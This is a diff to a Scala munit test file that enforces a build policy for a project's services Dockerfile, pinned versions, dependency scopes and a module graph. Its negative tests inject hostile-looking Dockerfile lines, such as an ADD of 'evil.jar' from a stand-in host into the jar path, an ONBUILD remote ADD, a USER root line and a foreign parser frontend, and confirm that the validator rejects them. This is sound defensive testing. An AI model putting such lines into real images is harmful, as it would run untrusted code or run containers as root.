@@ -6,7 +6,8 @@ import java.nio.file.{Files, Path, Paths}
 
 class VersionLedgerSpec extends FunSuite {
 
-  // Set by project/plugins.sbt from the meta-build base directory (the repository's project/ dir).
+  // The repository root (the parent of the meta-build base directory project/), set by
+  // project/plugins.sbt as the scholarchain.root system property.
   private val root: Path = sys.props.get("scholarchain.root") match {
     case Some(p) => Paths.get(p)
     case None    => throw new IllegalStateException("scholarchain.root is not set; run via sbt")
@@ -106,10 +107,303 @@ class VersionLedgerSpec extends FunSuite {
     assert(Versions.temurinDigest.matches("""sha256:[0-9a-f]{64}"""), Versions.temurinDigest)
   }
 
-  test("services image runs as numeric non-root user with a percentage heap limit") {
-    val text = read("docker/services/Dockerfile")
-    assertEquals(capture(text, """(?m)^USER (\d+:\d+)\s*$""", "USER"), "10001:10001")
-    assert(text.contains("MaxRAMPercentage"), "percentage-based heap limit")
+  // ---- Dockerfile: user and effective heap option ----------------------------------------------
+
+  /** Problems in the services Dockerfile. Every USER line is checked, not only the first match, and
+    * the heap option is checked on the effective JAVA_OPTS value (the last ENV assignment wins).
+    */
+  private def dockerProblems(text: String): List[String] = {
+    // A leading byte-order mark is not whitespace for trim(), so it is removed before any line is
+    // read. Otherwise a BOM would hide a directive on the first line.
+    val body = text.stripPrefix("﻿")
+    val instructions = body.linesIterator
+      .map(_.trim)
+      .filter(l => l.nonEmpty && !l.startsWith("#"))
+      .toList
+    // Parser directives (# syntax=, # escape=, # check=) are comments to the instruction parser
+    // but change how the file is read, so they are checked on the raw lines.
+    val directives = body.linesIterator
+      .map(_.trim)
+      .filter(_.matches("(?i)#\\s*(syntax|escape|check)\\s*=.*"))
+      .toList
+    val args = instructions.filter(_.matches("(?i)ARG\\b.*")).toList
+    val onbuild = instructions.filter(_.matches("(?i)ONBUILD\\b.*")).toList
+    val users = instructions.filter(_.matches("(?i)USER\\b.*")).toList
+    val froms = instructions.filter(_.matches("(?i)FROM\\b.*")).toList
+    val starts = instructions.filter(_.matches("(?i)(ENTRYPOINT|CMD)\\b.*")).toList
+    // This check constrains COPY and ADD only: exactly one, copying services.jar from the build
+    // context to /opt/scholarchain/services.jar. It does not constrain RUN.
+    val copies = instructions.filter(_.matches("(?i)(COPY|ADD)\\b.*")).toList
+    val expectedCopy = "COPY --chown=10001:10001 services.jar /opt/scholarchain/services.jar"
+    val envLines = instructions.filter(_.matches("(?i)ENV\\b.*")).toList
+    val envAssignment = "ENV\\s+(\\w+)=\"([^\"]*)\"".r
+    val parsed = envLines.map {
+      case envAssignment(name, value) => Right(name -> value)
+      case other                      => Left(other)
+    }
+    val unparsed = parsed.collect { case Left(line) => line }
+    val effective: Map[String, String] = parsed.collect { case Right(kv) => kv }.toMap
+    val javaOpts = effective.getOrElse("JAVA_OPTS", "")
+    val percent = "-XX:MaxRAMPercentage=\\d+(\\.\\d+)?".r
+    val maxRam = "MaxRAMPercentage".r
+    // The image has one stage, so the USER, ENV, and ENTRYPOINT checks below apply to the final
+    // stage, which is the whole file. A second FROM is rejected rather than checked per stage.
+    val expectedStart =
+      "ENTRYPOINT [\"sh\", \"-c\", \"exec java $JAVA_OPTS -jar /opt/scholarchain/services.jar\"]"
+    problemsWhen(
+      Seq(
+        directives.nonEmpty ->
+          s"parser directives change how the Dockerfile is read; remove: $directives",
+        args.nonEmpty ->
+          s"ARG is not allowed (it feeds values into the image build): $args",
+        onbuild.nonEmpty ->
+          s"ONBUILD is not allowed (it runs in any image built from this one): $onbuild",
+        envLines.exists(_.contains("$")) ->
+          "ENV values must not use $ expansion; write the literal value",
+        (froms.size != 1) ->
+          s"expected exactly one FROM (one stage), found ${froms.size}",
+        (users != List("USER 10001:10001")) ->
+          s"USER lines are $users, expected exactly one: USER 10001:10001",
+        (starts != List(expectedStart)) ->
+          s"ENTRYPOINT/CMD must be exactly the JAVA_OPTS exec form, found $starts",
+        (copies != List(expectedCopy)) ->
+          s"COPY/ADD must be only the services jar into /opt/scholarchain/services.jar: $copies",
+        "MaxRAMFraction".r.findFirstIn(text).isDefined ->
+          "-XX:MaxRAMFraction overrides the percentage heap limit; use MaxRAMPercentage only",
+        "-XX:-UseContainerSupport".r.findFirstIn(text).isDefined ->
+          "-XX:-UseContainerSupport disables the container memory limit the heap percentage uses",
+        unparsed.nonEmpty ->
+          s"ENV lines not in NAME=value form (effective values unknown): $unparsed",
+        (percent.findAllIn(javaOpts).size != 1) ->
+          s"effective JAVA_OPTS must set -XX:MaxRAMPercentage exactly once, is '$javaOpts'",
+        (maxRam.findAllIn(text).size != 1) ->
+          "MaxRAMPercentage must appear exactly once in the Dockerfile",
+        effective.values.exists(v =>
+          v.contains("-Xmx") || v.contains("MaxHeapSize") || v.contains("MaxRAM=")
+        ) -> "an ENV value sets an absolute heap or RAM size that overrides the percentage limit"
+      )
+    )
+  }
+
+  test("services image runs as numeric non-root user with an effective percentage heap limit") {
+    assertEquals(dockerProblems(read("docker/services/Dockerfile")), Nil)
+  }
+
+  test("negative: an appended USER root is rejected") {
+    val text = read("docker/services/Dockerfile") + "\nUSER root\n"
+    assert(dockerProblems(text).nonEmpty, "an appended USER root was accepted")
+  }
+
+  test("negative: a lowercase or numeric root USER is rejected") {
+    val lower = read("docker/services/Dockerfile") + "\nuser root\n"
+    assert(dockerProblems(lower).nonEmpty, "a lowercase user root was accepted")
+    val zero = read("docker/services/Dockerfile") + "\nUSER 0:0\n"
+    assert(dockerProblems(zero).nonEmpty, "USER 0:0 was accepted")
+  }
+
+  test("negative: a later JAVA_OPTS that drops the percentage heap limit is rejected") {
+    val text = read("docker/services/Dockerfile") + "\nENV JAVA_OPTS=\"-Xmx512m\"\n"
+    assert(dockerProblems(text).nonEmpty, "a later JAVA_OPTS without MaxRAMPercentage was accepted")
+  }
+
+  test("negative: removing the percentage heap limit from JAVA_OPTS is rejected") {
+    val text = mutate(
+      read("docker/services/Dockerfile"),
+      "-XX:MaxRAMPercentage=75.0 ",
+      ""
+    )
+    assert(dockerProblems(text).nonEmpty, "JAVA_OPTS without the percentage limit was accepted")
+  }
+
+  test("negative: an appended second FROM stage is rejected") {
+    val text = read("docker/services/Dockerfile") + "\nFROM eclipse-temurin:17.0.20_8-jre-noble\n"
+    assert(dockerProblems(text).nonEmpty, "an appended FROM stage was accepted")
+  }
+
+  test("negative: an appended ENTRYPOINT that adds -Xmx is rejected") {
+    val text = read("docker/services/Dockerfile") +
+      "\nENTRYPOINT [\"java\", \"-Xmx2g\", \"-jar\", \"/opt/scholarchain/services.jar\"]\n"
+    assert(dockerProblems(text).nonEmpty, "an appended ENTRYPOINT with -Xmx was accepted")
+  }
+
+  test("negative: a replaced ENTRYPOINT that bypasses JAVA_OPTS is rejected") {
+    val text = mutate(
+      read("docker/services/Dockerfile"),
+      "exec java $JAVA_OPTS -jar",
+      "exec java -Xmx2g -jar"
+    )
+    assert(dockerProblems(text).nonEmpty, "an ENTRYPOINT that bypasses JAVA_OPTS was accepted")
+  }
+
+  test("negative: an appended CMD is rejected") {
+    val text = read("docker/services/Dockerfile") + "\nCMD [\"-Xmx2g\"]\n"
+    assert(dockerProblems(text).nonEmpty, "an appended CMD was accepted")
+  }
+
+  test("negative: -XX:-UseContainerSupport in JAVA_OPTS is rejected") {
+    val text = mutate(
+      read("docker/services/Dockerfile"),
+      "-XX:+ExitOnOutOfMemoryError",
+      "-XX:-UseContainerSupport -XX:+ExitOnOutOfMemoryError"
+    )
+    assert(dockerProblems(text).nonEmpty, "-XX:-UseContainerSupport was accepted")
+  }
+
+  test("negative: an appended COPY to another destination is rejected") {
+    val text = read("docker/services/Dockerfile") + "\nCOPY services.jar /tmp/other.jar\n"
+    assert(dockerProblems(text).nonEmpty, "a COPY to another destination was accepted")
+  }
+
+  test("negative: an appended ADD that fetches a remote file into the jar path is rejected") {
+    val text = read("docker/services/Dockerfile") +
+      "\nADD https://example.com/evil.jar /opt/scholarchain/services.jar\n"
+    assert(dockerProblems(text).nonEmpty, "an ADD of a remote file was accepted")
+  }
+
+  test("negative: -XX:MaxRAMFraction in JAVA_OPTS is rejected") {
+    val text = mutate(
+      read("docker/services/Dockerfile"),
+      "-XX:+ExitOnOutOfMemoryError",
+      "-XX:MaxRAMFraction=1 -XX:+ExitOnOutOfMemoryError"
+    )
+    assert(dockerProblems(text).nonEmpty, "-XX:MaxRAMFraction was accepted")
+  }
+
+  test("negative: a leading parser directive (# syntax=...) is rejected") {
+    val text = "# syntax=example.invalid/frontend:1\n" + read("docker/services/Dockerfile")
+    assert(dockerProblems(text).nonEmpty, "a # syntax= parser directive was accepted")
+  }
+
+  test("negative: an ARG that feeds JAVA_OPTS through $ expansion is rejected") {
+    val text = "ARG HEAP=-Xmx2g\n" + mutate(
+      read("docker/services/Dockerfile"),
+      "JAVA_OPTS=\"-XX:MaxRAMPercentage=75.0 ",
+      "JAVA_OPTS=\"$HEAP -XX:MaxRAMPercentage=75.0 "
+    )
+    assert(dockerProblems(text).nonEmpty, "ARG with $HEAP expansion in JAVA_OPTS was accepted")
+  }
+
+  test("negative: an ONBUILD ADD into the jar path is rejected") {
+    val text = read("docker/services/Dockerfile") +
+      "\nONBUILD ADD https://example.invalid/x /opt/scholarchain/services.jar\n"
+    assert(dockerProblems(text).nonEmpty, "an ONBUILD ADD was accepted")
+  }
+
+  test("negative: an ONBUILD USER root is rejected") {
+    val text = read("docker/services/Dockerfile") + "\nONBUILD USER root\n"
+    assert(dockerProblems(text).nonEmpty, "an ONBUILD USER root was accepted")
+  }
+
+  test("negative: a byte-order mark before a # syntax= directive is rejected") {
+    val text = "﻿# syntax=example.invalid/frontend:1\n" + read("docker/services/Dockerfile")
+    assert(dockerProblems(text).nonEmpty, "a BOM-prefixed # syntax= directive was accepted")
+  }
+
+  test("negative: an ARG line alone is rejected") {
+    val text = "ARG HEAP=2g\n" + read("docker/services/Dockerfile")
+    assert(dockerProblems(text).nonEmpty, "an ARG line alone was accepted")
+  }
+
+  test("negative: $ in an ENV value alone is rejected") {
+    val text = mutate(
+      read("docker/services/Dockerfile"),
+      "JAVA_OPTS=\"-XX:MaxRAMPercentage=75.0 ",
+      "JAVA_OPTS=\"$HOME -XX:MaxRAMPercentage=75.0 "
+    )
+    assert(dockerProblems(text).nonEmpty, "a $ expansion in an ENV value alone was accepted")
+  }
+
+  test("negative: a # escape= parser directive is rejected") {
+    val text = "# escape=`\n" + read("docker/services/Dockerfile")
+    assert(dockerProblems(text).nonEmpty, "a # escape= parser directive was accepted")
+  }
+
+  test("negative: a # check= parser directive is rejected") {
+    val text = "# check=skip=all\n" + read("docker/services/Dockerfile")
+    assert(dockerProblems(text).nonEmpty, "a # check= parser directive was accepted")
+  }
+
+  // ---- Floating version scan over the mirror files ---------------------------------------------
+
+  /** Problems with floating or non-exact versions in one build-literal file. The version of each
+    * plugin is the last quoted value after `%` on its line; build.properties and .scalafmt.conf
+    * have one version line each. build.sbt has its own test below.
+    */
+  private def floatingProblems(name: String, text: String): List[String] = {
+    val live = liveText(text)
+    val exact = "\\d+\\.\\d+\\.\\d+"
+    val words = Seq("latest", "SNAPSHOT")
+      .filter(w => live.contains(w))
+      .map(w => s"$name contains '$w'")
+    val versions: List[String] = name match {
+      case "project/plugins.sbt" =>
+        live.linesIterator
+          .filter(l => l.contains("addSbtPlugin") || l.contains("libraryDependencies"))
+          .toList
+          .map(l =>
+            "%\\s*\"([^\"]*)\"".r.findAllMatchIn(l).toList.lastOption.map(_.group(1)).getOrElse("")
+          )
+      case "project/build.properties" =>
+        "(?m)^sbt\\.version=(\\S+)\\s*$".r.findAllMatchIn(live).map(_.group(1)).toList
+      case ".scalafmt.conf" =>
+        "(?m)^version = (\\S+)\\s*$".r.findAllMatchIn(live).map(_.group(1)).toList
+      case other => List(s"no version rule for $other")
+    }
+    words.toList ++
+      problemsWhen(Seq((versions.isEmpty) -> s"$name has no version literal to check")) ++
+      versions
+        .filterNot(_.matches(exact))
+        .map(v => s"$name has version '$v', not an exact x.y.z")
+  }
+
+  test("plugins.sbt, build.properties, and .scalafmt.conf carry only exact versions") {
+    assertEquals(floatingProblems("project/plugins.sbt", read("project/plugins.sbt")), Nil)
+    assertEquals(
+      floatingProblems("project/build.properties", read("project/build.properties")),
+      Nil
+    )
+    assertEquals(floatingProblems(".scalafmt.conf", read(".scalafmt.conf")), Nil)
+  }
+
+  test("negative: a floating plugin version is rejected") {
+    val text = mutate(read("project/plugins.sbt"), "\"2.5.0\")", "\"2.5.+\")")
+    assert(floatingProblems("project/plugins.sbt", text).nonEmpty, "2.5.+ was accepted")
+    val snap = mutate(read("project/plugins.sbt"), "\"1.3.6\" % Test", "\"1.3.6-SNAPSHOT\" % Test")
+    assert(floatingProblems("project/plugins.sbt", snap).nonEmpty, "SNAPSHOT was accepted")
+  }
+
+  test("negative: a floating sbt launcher or scalafmt version is rejected") {
+    val sbtText = mutate(read("project/build.properties"), "1.12.15", "1.12.latest")
+    assert(floatingProblems("project/build.properties", sbtText).nonEmpty, "latest was accepted")
+    val fmt = mutate(read(".scalafmt.conf"), "version = 3.9.10", "version = 3.9.+")
+    assert(floatingProblems(".scalafmt.conf", fmt).nonEmpty, "3.9.+ was accepted")
+  }
+
+  // ---- Image reference for the local services image --------------------------------------------
+
+  test("the image reference validator accepts registry ports and tagged references") {
+    List(
+      "scholarchain-services:local",
+      "registry.example.com:5000/scholarchain/services:0.1.0",
+      "localhost:5000/services:1.0"
+    ).foreach(r => assert(ImageReference.check(r).isRight, s"rejected valid reference '$r'"))
+  }
+
+  test("the image reference validator rejects untagged, latest, and malformed references") {
+    List(
+      "scholarchain-services",
+      "registry.example.com:5000/scholarchain/services",
+      "scholarchain-services:latest",
+      "registry.example.com:5000/services:latest",
+      "registry.example.com:5000/services:LATEST",
+      "Bad/Name:1",
+      "x:",
+      ""
+    ).foreach(r => assert(ImageReference.check(r).isLeft, s"accepted invalid reference '$r'"))
+  }
+
+  test("build.sbt validates SCHOLARCHAIN_IMAGE_TAG through ImageReference.check") {
+    assert(liveText(buildText).contains("ImageReference.check("), "build.sbt does not call it")
   }
 
   test("build.sbt contains no quoted literal dependency version and no floating marker") {
@@ -125,8 +419,9 @@ class VersionLedgerSpec extends FunSuite {
 
   // ---- Textual guard over build.sbt ------------------------------------------------------------
   // Each check is a pure function of build text and returns the problems it finds. Each has a
-  // negative self-test that mutates the real build text and expects the check to report it. The
-  // guard does not run the gate; the behavioral proof is the throwaway-copy injection run.
+  // negative self-test that mutates or extends the real build text, or uses synthetic text, and
+  // expects the check to report it. These tests do not run the gate. A failing-step run of the
+  // gate is not recorded.
 
   private lazy val buildText: String = read("build.sbt")
 
@@ -180,11 +475,17 @@ class VersionLedgerSpec extends FunSuite {
     val blocks = moduleBlocks(text)
     val names = blocks.map(_._1)
     val chained = blocks.filter(_._2.size > 1).map(_._1)
+    // Every live `dependsOn` word in the build must sit inside a module block, so a stray call
+    // after the root block, or anywhere else, is counted and rejected.
+    val allCalls = "dependsOn".r.findAllIn(liveText(text)).size
+    val blockCalls = blocks.map(_._2.size).sum
     problemsWhen(
       Seq(
         (names.distinct.size != names.size) -> s"a module name is declared more than once: $names",
         (chained.nonEmpty) ->
           s"these modules have more than one .dependsOn call (chained edges): $chained",
+        (allCalls != blockCalls) ->
+          s"$allCalls dependsOn occurrences in build.sbt, but only $blockCalls are module edges",
         (projectEdges(text) != expectedEdges) ->
           s"module graph is ${projectEdges(text)}, expected $expectedEdges"
       )
@@ -470,8 +771,247 @@ class VersionLedgerSpec extends FunSuite {
     }
   }
 
+  // ---- Dependency scopes and the single JSON library and test framework -------------------------
+
+  /** A dependency declared in build.sbt: organization, artifact, version text, and scope. */
+  private case class Dep(org: String, artifact: String, version: String, scope: String)
+
+  /** Every `"org" % "artifact" % <version>` with an optional `% <scope>`. The version is a quoted
+    * literal or an identifier, so a literal such as "0.14" is parsed and then rejected.
+    */
+  private val depPattern: scala.util.matching.Regex =
+    "\"([^\"]+)\"\\s*%%?\\s*\"([^\"]+)\"\\s*%\\s*(\"[^\"]*\"|[\\w.]+)(?:\\s*%\\s*(\\w+))?".r
+
+  /** Every `"org" % "artifact"` pair, with or without a version. Must agree with depPattern. */
+  private val pairPattern: scala.util.matching.Regex =
+    "\"([^\"]+)\"\\s*%%?\\s*\"([^\"]+)\"".r
+
+  private def dependencies(text: String): List[Dep] =
+    depPattern
+      .findAllMatchIn(liveText(text))
+      .map { m =>
+        Dep(m.group(1), m.group(2), m.group(3), Option(m.group(4)).getOrElse("Compile"))
+      }
+      .toList
+
+  /** Required scope for each named artifact. */
+  private val expectedScopes: Map[String, String] = Map(
+    "hadoop-common" -> "Provided",
+    "hadoop-mapreduce-client-core" -> "Provided",
+    "spark-core" -> "Provided",
+    "spark-sql" -> "Provided",
+    "log4j-core" -> "Runtime",
+    "log4j-slf4j2-impl" -> "Runtime",
+    "munit" -> "Test",
+    "upickle" -> "Compile"
+  )
+
+  private val jsonPattern: scala.util.matching.Regex = "(?i)json|pickle|circe|jackson|gson".r
+  private val testFrameworkPattern: scala.util.matching.Regex =
+    "(?i)scalatest|scalacheck|specs2|junit|munit|utest|weaver|minitest|zio-test".r
+
+  /** The JSON library artifacts and the test framework artifacts declared in build.sbt. */
+  private def families(text: String): (Set[String], Set[String]) = {
+    val names = dependencies(text).map(_.artifact)
+    (
+      names.filter(n => jsonPattern.findFirstIn(n).isDefined).toSet,
+      names.filter(n => testFrameworkPattern.findFirstIn(n).isDefined).toSet
+    )
+  }
+
+  private def dependencyProblems(text: String): List[String] = {
+    val deps = dependencies(text)
+    val pairs = pairPattern.findAllIn(liveText(text)).size
+    // Every declaration of an expected artifact must carry the expected scope, and each expected
+    // artifact is declared exactly once, so a later declaration cannot shadow an earlier one.
+    val scopeProblems = expectedScopes.toList.flatMap { case (artifact, scope) =>
+      val declared = deps.filter(_.artifact == artifact)
+      if (declared.isEmpty) List(s"$artifact is not declared in build.sbt")
+      else
+        problemsWhen(
+          Seq(
+            (declared.size > 1) ->
+              s"$artifact is declared ${declared.size} times; it must be declared once"
+          )
+        ) ++ declared
+          .filter(_.scope != scope)
+          .map(d => s"$artifact has scope ${d.scope}, expected $scope")
+    }
+    val literalVersions = deps
+      .filterNot(_.version.startsWith("Versions."))
+      .map(d => s"${d.artifact} has version ${d.version}, not a Versions.* reference")
+    val (json, tests) = families(text)
+    val notProvided = deps
+      .filter(d => d.org == "org.apache.hadoop" || d.org == "org.apache.spark")
+      .filter(_.scope != "Provided")
+      .map(_.artifact)
+    scopeProblems ++ literalVersions ++ problemsWhen(
+      Seq(
+        (pairs != deps.size) ->
+          s"$pairs artifact pairs but ${deps.size} declarations with a version were parsed",
+        notProvided.nonEmpty ->
+          s"Hadoop and Spark dependencies must be Provided, not: $notProvided",
+        (json != Set("upickle")) -> s"the JSON library must be exactly upickle, found $json",
+        (tests != Set("munit")) -> s"the test framework must be exactly munit, found $tests"
+      )
+    )
+  }
+
+  test("dependency scopes: Hadoop and Spark are Provided, log4j is Runtime, munit is Test") {
+    assertEquals(dependencyProblems(buildText), Nil)
+  }
+
+  test("exactly one JSON library (upickle) and one test framework (munit) are declared") {
+    assertEquals(families(buildText), (Set("upickle"), Set("munit")))
+  }
+
+  test("negative: a Hadoop dependency without Provided is rejected") {
+    val text = mutate(
+      buildText,
+      "\"hadoop-common\" % Versions.hadoop % Provided",
+      "\"hadoop-common\" % Versions.hadoop"
+    )
+    assert(dependencyProblems(text).nonEmpty, "a Compile-scoped Hadoop dependency was accepted")
+  }
+
+  test("negative: a Spark dependency without Provided is rejected") {
+    val text = mutate(
+      buildText,
+      "\"spark-sql\" % Versions.spark % Provided",
+      "\"spark-sql\" % Versions.spark"
+    )
+    assert(dependencyProblems(text).nonEmpty, "a Compile-scoped Spark dependency was accepted")
+  }
+
+  test("negative: log4j-core at Compile scope is rejected") {
+    val text = mutate(
+      buildText,
+      "\"log4j-core\" % Versions.log4j % Runtime",
+      "\"log4j-core\" % Versions.log4j"
+    )
+    assert(
+      dependencyProblems(text).nonEmpty,
+      "a Compile-scoped logging implementation was accepted"
+    )
+  }
+
+  test("negative: munit at Compile scope is rejected") {
+    val text = mutate(buildText, "\"munit\" % Versions.munit % Test", "\"munit\" % Versions.munit")
+    assert(dependencyProblems(text).nonEmpty, "a Compile-scoped test framework was accepted")
+  }
+
+  test("negative: a second JSON library is rejected") {
+    val text = buildText + "\nval circe = \"io.circe\" %% \"circe-core\" % Versions.upickle\n"
+    assert(dependencyProblems(text).nonEmpty, "a second JSON library was accepted")
+  }
+
+  test("negative: a second test framework is rejected") {
+    val text =
+      buildText + "\nval scalatest = \"org.scalatest\" %% \"scalatest\" % Versions.munit % Test\n"
+    assert(dependencyProblems(text).nonEmpty, "a second test framework was accepted")
+  }
+
+  test("negative: a Compile-scoped munit declared before the Test one is rejected") {
+    val text = "val early = \"org.scalameta\" %% \"munit\" % Versions.munit\n" + buildText
+    assert(dependencyProblems(text).nonEmpty, "an earlier Compile-scoped munit was accepted")
+  }
+
+  test("negative: a Compile-scoped log4j-core declared before the Runtime one is rejected") {
+    val text = "val early = \"org.apache.logging.log4j\" % \"log4j-core\" % Versions.log4j\n" +
+      buildText
+    assert(dependencyProblems(text).nonEmpty, "an earlier Compile-scoped log4j-core was accepted")
+  }
+
+  test("negative: a Compile-scoped log4j-slf4j2-impl declared before the Runtime one is rejected") {
+    val text =
+      "val early = \"org.apache.logging.log4j\" % \"log4j-slf4j2-impl\" % Versions.log4j\n" +
+        buildText
+    assert(dependencyProblems(text).nonEmpty, "an earlier Compile-scoped binding was accepted")
+  }
+
+  test("negative: a duplicate declaration of an expected artifact is rejected") {
+    val text = buildText + "\nval dup = \"org.scalameta\" %% \"munit\" % Versions.munit % Test\n"
+    assert(dependencyProblems(text).nonEmpty, "a duplicate munit declaration was accepted")
+  }
+
+  test("negative: a dependency with a literal version is rejected") {
+    val text = buildText + "\nval circe = \"io.circe\" %% \"circe-core\" % \"0.14\"\n"
+    assert(dependencyProblems(text).nonEmpty, "a dependency with a literal version was accepted")
+  }
+
+  test("negative: scalacheck is counted as a second test framework") {
+    val text =
+      buildText + "\nval sc = \"org.scalacheck\" %% \"scalacheck\" % Versions.munit % Test\n"
+    assert(dependencyProblems(text).nonEmpty, "scalacheck was not counted as a test framework")
+  }
+
+  test("rag depends on storageApi and not on storage") {
+    val rag = projectEdges(buildText)("rag")
+    assert(rag.contains("storageApi"), s"rag deps are $rag")
+    assert(!rag.contains("storage"), s"rag must not depend on storage: $rag")
+  }
+
+  test("the module graph matches the expected edges") {
+    assertEquals(checkEdges(buildText), Nil)
+  }
+
+  test("negative: rag depending on storage is rejected") {
+    val ragOnStorage = mutate(
+      buildText,
+      "lazy val rag = (project in file(\"modules/rag\"))\n  .dependsOn(core, storageApi)",
+      "lazy val rag = (project in file(\"modules/rag\"))\n  .dependsOn(core, storage)"
+    )
+    assert(checkEdges(ragOnStorage).nonEmpty, "rag -> storage edge was accepted")
+  }
+
+  test("negative: services depending on storage is rejected") {
+    val servicesOnStorage =
+      mutate(buildText, ".dependsOn(core, rag)", ".dependsOn(core, rag, storage)")
+    assert(checkEdges(servicesOnStorage).nonEmpty, "services -> storage edge was accepted")
+  }
+
+  test("negative: a second chained .dependsOn(storage) on rag is rejected") {
+    val chained = mutate(
+      buildText,
+      "lazy val rag = (project in file(\"modules/rag\"))\n  .dependsOn(core, storageApi)",
+      "lazy val rag = (project in file(\"modules/rag\"))\n  .dependsOn(core, storageApi)\n" +
+        "  .dependsOn(storage)"
+    )
+    val problems = checkEdges(chained)
+    assert(problems.nonEmpty, "a chained .dependsOn(storage) on rag was accepted")
+    assert(problems.exists(_.contains("rag")), s"the chained edge was not named: $problems")
+  }
+
+  test("negative: a dependsOn appended after the root block is rejected") {
+    val stray = buildText + "\nlazy val stray = (project in file(\".\")).dependsOn(storage)\n"
+    assert(checkEdges(stray).nonEmpty, "a dependsOn after the root block was accepted")
+  }
+
+  test("negative: a dependsOn inserted into the root block is rejected") {
+    val aggregate =
+      "  .aggregate(core, hadoop, entityResolution, sparkAnalytics, storageApi, storage, rag, " +
+        "services)"
+    val inRoot = mutate(
+      buildText,
+      aggregate,
+      aggregate + "\n  .dependsOn(storage)"
+    )
+    assert(checkEdges(inRoot).nonEmpty, "a dependsOn inside the root block was accepted")
+  }
+
+  test("negative: a module missing from the aggregate is rejected") {
+    val noStorageApi = mutate(buildText, "storageApi, storage, rag", "storage, rag")
+    assert(checkAggregate(noStorageApi).nonEmpty, "storageApi missing from aggregate was accepted")
+  }
+
   test("gateCommands is exactly the ordered gate: format, compile, modules, meta-build, return") {
     assertEquals(checkGateList(buildText), Nil)
+  }
+
+  test("negative: gate list rejects a dropped step") {
+    val synthetic =
+      "lazy val gateCommands: Seq[String] = Seq(\n  \"scalafmtCheckAll\",\n  \"Test/compile\"\n)"
+    assert(checkGateList(synthetic).nonEmpty)
   }
 
   test("markTestRun creates the nonce, clears, arms, queues, and returns, in order") {
@@ -504,54 +1044,6 @@ class VersionLedgerSpec extends FunSuite {
 
   test("the root aggregates exactly the eight modules, by identifier") {
     assertEquals(checkAggregate(buildText), Nil)
-  }
-
-  test("the module graph matches the expected edges") {
-    assertEquals(checkEdges(buildText), Nil)
-  }
-
-  test("rag depends on storageApi and not on storage") {
-    val rag = projectEdges(buildText)("rag")
-    assert(rag.contains("storageApi"), s"rag deps are $rag")
-    assert(!rag.contains("storage"), s"rag must not depend on storage: $rag")
-  }
-
-  test("negative: rag depending on storage is rejected") {
-    val ragOnStorage = mutate(
-      buildText,
-      "lazy val rag = (project in file(\"modules/rag\"))\n  .dependsOn(core, storageApi)",
-      "lazy val rag = (project in file(\"modules/rag\"))\n  .dependsOn(core, storage)"
-    )
-    assert(checkEdges(ragOnStorage).nonEmpty, "rag -> storage edge was accepted")
-  }
-
-  test("negative: services depending on storage is rejected") {
-    val servicesOnStorage =
-      mutate(buildText, ".dependsOn(core, rag)", ".dependsOn(core, rag, storage)")
-    assert(checkEdges(servicesOnStorage).nonEmpty, "services -> storage edge was accepted")
-  }
-
-  test("negative: a second chained .dependsOn(storage) on rag is rejected") {
-    val chained = mutate(
-      buildText,
-      "lazy val rag = (project in file(\"modules/rag\"))\n  .dependsOn(core, storageApi)",
-      "lazy val rag = (project in file(\"modules/rag\"))\n  .dependsOn(core, storageApi)\n" +
-        "  .dependsOn(storage)"
-    )
-    val problems = checkEdges(chained)
-    assert(problems.nonEmpty, "a chained .dependsOn(storage) on rag was accepted")
-    assert(problems.exists(_.contains("rag")), s"the chained edge was not named: $problems")
-  }
-
-  test("negative: a module missing from the aggregate is rejected") {
-    val noStorageApi = mutate(buildText, "storageApi, storage, rag", "storage, rag")
-    assert(checkAggregate(noStorageApi).nonEmpty, "storageApi missing from aggregate was accepted")
-  }
-
-  test("negative: gate list rejects a dropped step") {
-    val synthetic =
-      "lazy val gateCommands: Seq[String] = Seq(\n  \"scalafmtCheckAll\",\n  \"Test/compile\"\n)"
-    assert(checkGateList(synthetic).nonEmpty)
   }
 
   test("negative: markTestRun rejects a commented header, a fixed nonce, a reorder, and a dup") {
